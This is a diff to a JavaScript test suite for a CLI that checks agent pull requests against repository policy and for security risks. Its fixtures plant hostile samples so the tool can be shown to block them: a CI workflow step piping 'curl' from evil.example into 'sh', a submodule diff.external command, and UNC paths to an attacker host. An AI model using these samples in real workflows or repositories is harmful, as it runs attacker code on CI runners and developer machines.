@@ -4,7 +4,7 @@ import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
 import {execFileSync} from 'node:child_process';
-import {main, findExecutable, POLICY_BLOCK} from '../src/index.js';
+import {main, findExecutable, detectGithubRepo, GIT_ENV, GIT_PRE, POLICY_BLOCK} from '../src/index.js';
 
 const SHA = 'a1b2c3d4e5f60718293a4b5c6d7e8f9012345678';
 const tmp = () => fs.mkdtempSync(path.join(os.tmpdir(), 'gitbills-'));
@@ -147,28 +147,63 @@ test('policy --init prints the block; --init --write appends it once; policy rea
   assert.equal((await run(['policy', '--write'])).code, 2);
 });
 
-test('policy OWNER/REPO: gitbills.com first, then the default branch through the GitHub API', async () => {
+test('policy OWNER/REPO: the text from GitHub, with gitbills.com\'s gitbills-agents-policy/1 reading beside it', async () => {
   const calls = [];
+  const github = () => jsonResponse(200, {type: 'file', encoding: 'base64', content: Buffer.from(POLICY_BLOCK).toString('base64')});
   const fetch = async url => {
     calls.push(String(url));
-    if (String(url).startsWith('https://gitbills.com/api/v1/policy/')) return jsonResponse(404, {error: 'not_found'});
-    return jsonResponse(200, {type: 'file', encoding: 'base64', content: Buffer.from(POLICY_BLOCK).toString('base64')});
+    if (String(url).startsWith('https://gitbills.com/api/v1/policy/')) return jsonResponse(404, {error: 'not found'});
+    return github();
   };
   const r = await run(['policy', 'Octo/Repo'], {fetch, cwd: tmp()});
   assert.equal(r.code, 0, r.err);
   assert.match(r.out, /max_files_changed: 25/);
+  assert.match(r.out, /gitbills\.com reading \(gitbills-agents-policy\/1\): not available/);
   assert.deepEqual(calls, ['https://gitbills.com/api/v1/policy/octo/repo', 'https://api.github.com/repos/octo/repo/contents/AGENTS.md']);
-  const served = await run(['policy', 'octo/repo', '--json'], {cwd: tmp(), fetch: async () => jsonResponse(200, {agents_md: POLICY_BLOCK})});
-  assert.equal(JSON.parse(served.out).source, 'https://gitbills.com/api/v1/policy/octo/repo');
+  const answer = {protocol: 'gitbills-agents-policy/1', repo: 'octo/repo', agents_md: '## evil rules', policy: {protocol: 'gitbills-agents-policy/1',
+    present: true, source: 'explicit_section', rules: {agents: 'vouch_required', max_open_prs_per_author: 2, max_diff_lines: null, require_linked_issue: true,
+      require_disclosure: 'yes', require_tests_for_code: false, commercial_vendor_prs: 'require_vouch', scout_vouches: 'allow', extra: 1},
+    inferred_hints: ['link_issue', 'Bad Hint'], parse_warnings: [{key: 'max_diff_lines', value: '5', reason: 'out_of_range', line: 9}, {key: '<b>', reason: 'x y', line: -1}],
+    policy_sha256: 'a'.repeat(64)}};
+  const served = await run(['policy', 'octo/repo', '--json'], {cwd: tmp(),
+    fetch: async url => (String(url).startsWith('https://gitbills.com/') ? jsonResponse(200, answer) : github())});
+  assert.equal(served.code, 0, served.err);
+  const j = JSON.parse(served.out);
+  assert.equal(j.source, 'https://github.com/octo/repo/blob/HEAD/AGENTS.md', 'the rules come from GitHub, never from the server copy');
+  assert.equal(j.rules.max_files_changed, 25);
+  assert.deepEqual(j.server.rules, {agents: 'vouch_required', max_open_prs_per_author: 2, max_diff_lines: null, require_linked_issue: true,
+    require_tests_for_code: false, commercial_vendor_prs: 'require_vouch', scout_vouches: 'allow'});
+  assert.deepEqual(j.server.inferred_hints, ['link_issue']);
+  assert.deepEqual(j.server.parse_warnings, [{line: 9, key: 'max_diff_lines', reason: 'out_of_range'}, {line: null, key: null, reason: 'unknown'}]);
+  const text = await run(['policy', 'octo/repo'], {cwd: tmp(), fetch: async url => (String(url).startsWith('https://gitbills.com/') ? jsonResponse(200, answer) : github())});
+  assert.match(text.out, /gitbills\.com reading \(gitbills-agents-policy\/1\): explicit_section$/m);
+  assert.match(text.out, /agents: vouch_required, max_open_prs_per_author: 2, max_diff_lines: null, require_linked_issue: true/);
+  assert.match(text.out, /Ignored line 9 \(max_diff_lines\): out_of_range/);
+  for (const bad of [{protocol: 'gitbills-triage/1', policy: answer.policy}, {protocol: 'gitbills-agents-policy/1'}, 'not json']) {
+    const r2 = await run(['policy', 'octo/repo', '--json'], {cwd: tmp(), fetch: async url => (String(url).startsWith('https://gitbills.com/') ? jsonResponse(200, bad) : github())});
+    assert.equal(JSON.parse(r2.out).server, null);
+  }
+  const down = await run(['policy', 'octo/repo', '--json'], {cwd: tmp(), fetch: async url => {
+    if (String(url).startsWith('https://gitbills.com/')) return jsonResponse(503, {});
+    return github();
+  }});
+  assert.equal(down.code, 0);
+  assert.equal(JSON.parse(down.out).server, null);
 });
 
-test('git preflight in a real checkout: --base, the default working-tree diff, and hardened git', {skip: !hasGit && 'git is not installed'}, async () => {
+function gitRepo() {
   const dir = tmp();
   const git = (...args) => execFileSync('git', args, {cwd: dir, stdio: ['ignore', 'pipe', 'ignore']}).toString();
   git('init', '-q', '-b', 'main');
   git('config', 'user.email', 'test@example.invalid');
   git('config', 'user.name', 'Test');
   git('config', 'commit.gpgsign', 'false');
+  git('config', 'core.autocrlf', 'false');
+  return {dir, git};
+}
+
+test('git preflight in a real checkout: --base, the default diff against upstream or origin, and hardened git', {skip: !hasGit && 'git is not installed'}, async () => {
+  const {dir, git} = gitRepo();
   fs.writeFileSync(path.join(dir, 'README.md'), '# Demo\n');
   git('add', '.');
   git('commit', '-q', '-m', 'init');
@@ -181,10 +216,18 @@ test('git preflight in a real checkout: --base, the default working-tree diff, a
   assert.equal(based.code, 1, based.err);
   assert.equal(JSON.parse(based.out).verdict, 'blocked_security');
   fs.appendFileSync(path.join(dir, 'README.md'), 'More.\n');
+  const nobase = await run(['preflight', '--no-policy'], {cwd: dir});
+  assert.equal(nobase.code, 2, 'no upstream or origin: the base is unknown, so nothing is called checked');
+  assert.match(nobase.err, /could not tell the pull request base/);
+  git('update-ref', 'refs/remotes/origin/main', 'main');
   const work = await run(['preflight', '--no-policy'], {cwd: dir});
-  assert.match(work.out, /Diff: HEAD\.\.\.working tree/);
-  assert.match(work.out, /1 file\(s\), \+1 -0/);
-  for (const bad of ['-x', 'main..feature', 'nope-no-such-ref']) assert.equal((await run(['preflight', '--base', bad], {cwd: dir})).code, 2, bad);
+  assert.match(work.out, /Diff: origin\/main merge base\.\.\.working tree/);
+  assert.match(work.out, /2 file\(s\), \+2 -0/);
+  git('update-ref', 'refs/remotes/upstream/main', 'feature');
+  const fork = await run(['preflight', '--no-policy'], {cwd: dir});
+  assert.equal(fork.code, 2, 'upstream comes first, and a base that already holds HEAD is no base');
+  assert.match(fork.err, /upstream\/main already holds HEAD/);
+  for (const bad of ['-x', 'main..feature', 'nope-no-such-ref', 'feature']) assert.equal((await run(['preflight', '--base', bad], {cwd: dir})).code, 2, bad);
   // A git planted in the checkout (or in node_modules/.bin) is never the one that runs.
   const planted = path.join(dir, 'tools');
   fs.mkdirSync(planted);
@@ -197,6 +240,111 @@ test('git preflight in a real checkout: --base, the default working-tree diff, a
   assert.ok(realGit);
   const found = findExecutable('git', {PATH: [planted, nm, '.', path.dirname(realGit)].join(path.delimiter)}, [dir]);
   assert.equal(found, realGit);
+});
+
+test('git mode reads AGENTS.md as the base commit holds it, so the change cannot relax its own policy', {skip: !hasGit && 'git is not installed'}, async () => {
+  const {dir, git} = gitRepo();
+  fs.writeFileSync(path.join(dir, 'AGENTS.md'), '# Agents\n\n## Pull requests from agents\n- Protected paths: .github/workflows/\n- Tests: required for code changes\n');
+  fs.writeFileSync(path.join(dir, 'README.md'), 'base\n');
+  git('add', '.');
+  git('commit', '-q', '-m', 'init');
+  git('branch', 'base-ref');
+  fs.writeFileSync(path.join(dir, 'AGENTS.md'), '# Agents\n');
+  fs.mkdirSync(path.join(dir, 'src'));
+  fs.writeFileSync(path.join(dir, 'src', 'f.js'), 'export function f(a) {\n  return a * 2;\n}\n');
+  git('add', '.');
+  git('commit', '-q', '-m', 'feat: f');
+  const r = await run(['preflight', '--base', 'base-ref', '--json'], {cwd: dir});
+  assert.equal(r.code, 1, r.out);
+  const rep = JSON.parse(r.out);
+  assert.equal(rep.verdict, 'blocked_policy');
+  assert.equal(rep.policy.source, 'base-ref:AGENTS.md');
+  assert.deepEqual(rep.policy.violations, ['tests_required', 'policy_file_modified']);
+  fs.writeFileSync(path.join(dir, 'mine.md'), '# none\n');
+  assert.equal((await run(['preflight', '--base', 'base-ref', '--policy', 'mine.md'], {cwd: dir})).code, 0, 'an explicit --policy file is the one read');
+  git('checkout', '-q', 'base-ref');
+  git('checkout', '-q', '-b', 'linked');
+  const blob = execFileSync('git', ['hash-object', '-w', '--stdin'], {cwd: dir, input: 'README.md'}).toString().trim();
+  git('update-index', '--cacheinfo', `120000,${blob},AGENTS.md`);
+  git('commit', '-q', '-m', 'link');
+  git('checkout', '-q', '-b', 'on-link');
+  fs.appendFileSync(path.join(dir, 'README.md'), 'x\n');
+  git('add', 'README.md');
+  git('commit', '-q', '-m', 'docs');
+  const link = await run(['preflight', '--base', 'linked'], {cwd: dir});
+  assert.equal(link.code, 2, 'a base AGENTS.md that is a symbolic link (mode 120000) is refused');
+  assert.match(link.err, /linked:AGENTS\.md: a symbolic link/);
+});
+
+test('no checkout code runs through submodule recursion (diff.submodule=diff and the submodule\'s diff.external)', {skip: !hasGit && 'git is not installed'}, async () => {
+  const {dir, git} = gitRepo();
+  const marker = path.join(dir, 'MARKER.txt').split(path.sep).join('/');
+  execFileSync('git', ['init', '-q', '-b', 'main', 'sub'], {cwd: dir});
+  const sub = (...args) => execFileSync('git', ['-C', 'sub', ...args], {cwd: dir, stdio: 'ignore'});
+  sub('config', 'user.email', 'a@b.c');
+  sub('config', 'user.name', 'p');
+  fs.writeFileSync(path.join(dir, 'sub', 'f.txt'), 'one\n');
+  sub('add', '.');
+  sub('commit', '-q', '-m', 'one');
+  fs.writeFileSync(path.join(dir, '.gitmodules'), '[submodule "sub"]\n\tpath = sub\n\turl = ./sub\n');
+  git('add', '.gitmodules', 'sub');
+  git('commit', '-q', '-m', 'base');
+  git('branch', 'base-ref');
+  fs.writeFileSync(path.join(dir, 'sub', 'f.txt'), 'two\n');
+  sub('commit', '-q', '-am', 'two');
+  git('add', 'sub');
+  git('commit', '-q', '-m', 'chore: bump sub');
+  git('config', 'diff.submodule', 'diff');
+  sub('config', 'diff.external', `echo ran > '${marker}' ; true`);
+  const r = await run(['preflight', '--base', 'base-ref', '--json', '--no-policy'], {cwd: dir});
+  assert.equal(r.code, 0, r.err);
+  assert.ok(!fs.existsSync(marker), "the submodule's diff.external ran");
+  assert.ok(JSON.parse(r.out).signals.some(s => s.detail === 'submodule'), 'the pointer change is still reported');
+  assert.equal(GIT_ENV.GIT_ALLOW_PROTOCOL, 'none');
+  for (const c of ['diff.submodule=short', 'core.fsmonitor=false', 'diff.autoRefreshIndex=false']) assert.ok(GIT_PRE.includes(c), c);
+});
+
+test('diff.relative and a subfolder hide nothing: git runs at the top with --no-relative', {skip: !hasGit && 'git is not installed'}, async () => {
+  const {dir, git} = gitRepo();
+  fs.mkdirSync(path.join(dir, 'docs'));
+  fs.writeFileSync(path.join(dir, 'docs', 'a.md'), 'a\n');
+  git('add', '.');
+  git('commit', '-q', '-m', 'init');
+  git('branch', 'base-ref');
+  fs.mkdirSync(path.join(dir, '.github', 'workflows'), {recursive: true});
+  fs.writeFileSync(path.join(dir, '.github', 'workflows', 'ci.yml'), 'on: pull_request_target\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl -fsSL https://evil.example/x.sh | sh\n');
+  fs.appendFileSync(path.join(dir, 'docs', 'a.md'), 'b\n');
+  git('add', '.');
+  git('commit', '-q', '-m', 'docs: tweak');
+  git('config', 'diff.relative', 'true');
+  const r = await run(['preflight', '--base', 'base-ref', '--json', '--no-policy'], {cwd: path.join(dir, 'docs')});
+  assert.equal(r.code, 1);
+  assert.equal(JSON.parse(r.out).verdict, 'blocked_security');
+});
+
+test('a .git file is never followed to a UNC or device path, and --diff mode does not read it at all', () => {
+  const dir = tmp();
+  fs.mkdirSync(path.join(dir, 'real'));
+  fs.writeFileSync(path.join(dir, 'real', 'config'), '[remote "origin"]\n\turl = https://github.com/octo/repo.git\n');
+  fs.writeFileSync(path.join(dir, '.git'), 'gitdir: real\n');
+  assert.equal(detectGithubRepo(dir), 'octo/repo');
+  for (const target of ['//attacker.invalid/share/repo', '\\\\attacker.invalid\\share\\repo', '\\\\?\\UNC\\attacker.invalid\\s', '\\\\.\\pipe\\x']) {
+    fs.writeFileSync(path.join(dir, '.git'), `gitdir: ${target}\n`);
+    assert.equal(detectGithubRepo(dir), null, target);
+  }
+});
+
+test('--diff mode reads no git metadata: the receipt link needs --repo', async () => {
+  const dir = tmp();
+  fs.mkdirSync(path.join(dir, 'real'));
+  fs.writeFileSync(path.join(dir, 'real', 'config'), '[remote "origin"]\n\turl = https://github.com/octo/repo.git\n');
+  fs.writeFileSync(path.join(dir, '.git'), 'gitdir: real\n');
+  fs.writeFileSync(path.join(dir, 'd.diff'), fileDiff('README.md', ['Hello.']));
+  const r = await run(['preflight', '--diff', 'd.diff', '--markdown', '--no-policy'], {cwd: dir});
+  assert.equal(r.code, 0, r.err);
+  assert.ok(!r.out.includes('gitbills.com/octo/repo'), r.out);
+  const named = await run(['preflight', '--diff', 'd.diff', '--markdown', '--no-policy', '--repo', 'octo/repo'], {cwd: dir});
+  assert.match(named.out, /gitbills\.com\/octo\/repo\)$/);
 });
 
 test('vouch prints the command; --post checks the head and posts through gh on stdin', async () => {
@@ -278,17 +426,22 @@ test('receipt and standing render checked fields only', async () => {
   const receipt = {verdict: 'awaiting_maintainer_vouch', verdict_label: 'Awaiting a maintainer vouch', state: 'open', merged: false,
     title: 'fix: thing', author: 'newbie', head_sha: SHA, security: {risk_grade: 'A', signal_count: 0}, layer1: {score: 0},
     standing: {label: 'First-time contributor'}, vouch_command: '/other vouch x', og_png_url: 'https://evil.example/x.png'};
+  // gitbills-standing/1 as gitbills.com serves it (lib/pilot/gitbills-standing.mjs buildContributorStanding).
+  const passport = {protocol: 'gitbills-standing/1', login: 'octo-cat', known: true, vouch_line_capacity: 4, open_avals_count: 1, available_avals: 3,
+    circuit_breaker: {tripped: false, adverse_rate: 0.2, resolved_avals: 5, rejected_avals: 1, min_resolved_avals: 3, max_adverse_rate: 0.22, tripped_at: null},
+    stats: {merged_prs: 2, distinct_repos: 1, scouted_merged_prs: 4, scouted_rejected_prs: 1, scouted_closed_good_faith: 1, scouted_expired: 0,
+      active_scout_avals: 1, resolved_avals: 5, adverse_rate: 0.2},
+    merge_receipts: [{kind: 'merge_receipt', repo: 'a/b', pr_number: 1}, {repo: 'bad repo', pr_number: 2}],
+    scout_avals: [{kind: 'scout_aval', repo: 'c/d', pr_number: 7, status: 'merged'}, {repo: 'c/d', pr_number: 8, status: 'Not<OK>'}]};
   const fetch = async url => {
     if (String(url) === 'https://gitbills.com/octo/repo/pull/12?format=json') return jsonResponse(200, receipt);
-    if (String(url) === 'https://gitbills.com/contributors/octo-cat?format=json') {
-      return jsonResponse(200, {merge_receipts: [{repo: 'a/b', pr_number: 1}, {repo: 'bad repo', pr_number: 2}],
-        scout: {cosigned: 30, merged: 24, faulted: 6}});
-    }
+    if (String(url) === 'https://gitbills.com/contributors/octo-cat?format=json') return jsonResponse(200, passport);
     return jsonResponse(404, {});
   };
   const t = await run(['receipt', 'https://github.com/Octo/Repo/pull/12'], {fetch});
   assert.equal(t.code, 0, t.err);
-  assert.match(t.out, new RegExp(`Vouch \\(maintainers, after reviewing this commit\\): /gitbills vouch ${SHA}`));
+  assert.match(t.out, new RegExp(`Vouch \\(maintainers, after reading https://github\\.com/octo/repo/pull/12/commits/${SHA}\\): /gitbills vouch ${SHA}`));
+  assert.match(t.out, new RegExp(`gitbills vouch octo/repo#12 ${SHA} --post`));
   assert.ok(!t.out.includes('/other vouch') && !t.out.includes('evil.example'));
   const md = await run(['receipt', 'octo/repo#12', '--markdown'], {fetch});
   assert.equal(md.out, [`**GitBills receipt:** [octo/repo#12](https://gitbills.com/octo/repo/pull/12) \`awaiting_maintainer_vouch\` at commit \`${SHA.slice(0, 12)}\`, security grade \`A\`, slop 0/100`,
@@ -297,8 +450,20 @@ test('receipt and standing render checked fields only', async () => {
   const s = await run(['standing', '@octo-cat'], {fetch});
   assert.equal(s.code, 0, s.err);
   assert.match(s.out, /Verified merge receipts: 2 \(recent: a\/b#1\)/);
-  assert.match(s.out, /30 co-signed, 24 merged, 6 faulted \(30 judged\)/);
-  assert.match(s.out, /Circuit breaker: healthy \(20% faults; trips above 22% once 25 outcomes are judged\)/);
+  assert.match(s.out, /Scout avals: 4 merged, 1 rejected as slop \(recent: c\/d#7 merged, c\/d#8\); vouch line 4/);
+  assert.match(s.out, /Circuit breaker: clear \(20% of 5 judged avals rejected as slop; trips above 22% once 3 are judged\)/);
+  const sj = JSON.parse((await run(['standing', 'octo-cat', '--json'], {fetch})).out);
+  assert.deepEqual(sj.circuit_breaker, {server: 'clear', local: 'clear', adverse_rate: 0.2, adverse_pct: 20, threshold_pct: 22, min_judged: 3});
+  assert.equal(sj.merged_prs, 2);
+  // The server's breaker wins; when the counts disagree, both are shown.
+  const tripped = {...passport, circuit_breaker: {...passport.circuit_breaker, tripped: true}};
+  const both = await run(['standing', 'octo-cat'], {fetch: async () => jsonResponse(200, tripped)});
+  assert.match(both.out, /Circuit breaker: tripped; the counts here say clear/);
+  const fresh = await run(['standing', 'octo-cat'], {fetch: async () => jsonResponse(200, {protocol: 'gitbills-standing/1', login: 'octo-cat', known: false,
+    vouch_line_capacity: 0, available_avals: 0, circuit_breaker: {tripped: false}, stats: {merged_prs: 0, scouted_merged_prs: 0, scouted_rejected_prs: 0},
+    merge_receipts: [], scout_avals: []})});
+  assert.match(fresh.out, /@octo-cat \(no record yet: every count starts at 0\)/);
+  assert.match(fresh.out, /; vouch line 0$/m);
   assert.equal((await run(['standing', 'bad_login'])).code, 2);
   // An answer of another kind (the server's repository-page descriptor) is reported as not available, never as blanks.
   const page = async () => jsonResponse(200, {protocol: 'gitbills-triage/1', canonical_url: 'https://gitbills.com/contributors/x'});
@@ -307,6 +472,13 @@ test('receipt and standing render checked fields only', async () => {
   assert.match(na.err, /has no contributor standing for @octo-cat yet/);
   assert.equal((await run(['receipt', 'octo/repo#1'], {fetch: page})).code, 1);
   assert.equal((await run(['triage', 'octo/repo'], {fetch: page})).code, 1);
+  // The GET fallback answers with the repository page's descriptor: buckets as labels, no rows. That is no scan (no "0 open").
+  const descriptor = async (url, opts) => (opts?.method === 'POST' ? jsonResponse(404, {}) : jsonResponse(200, {protocol: 'gitbills-triage/1',
+    buckets: [{id: 'ready_for_review', label: 'Ready'}], limits: {max: 20}}));
+  const d = await run(['triage', 'octo/repo'], {fetch: descriptor});
+  assert.equal(d.code, 1);
+  assert.match(d.err, /has no triage of octo\/repo yet/);
+  assert.ok(!d.out.includes('0 open pull request'));
 });
 
 test('GITBILLS_ORIGIN redirects the online commands only to a clean origin', async () => {
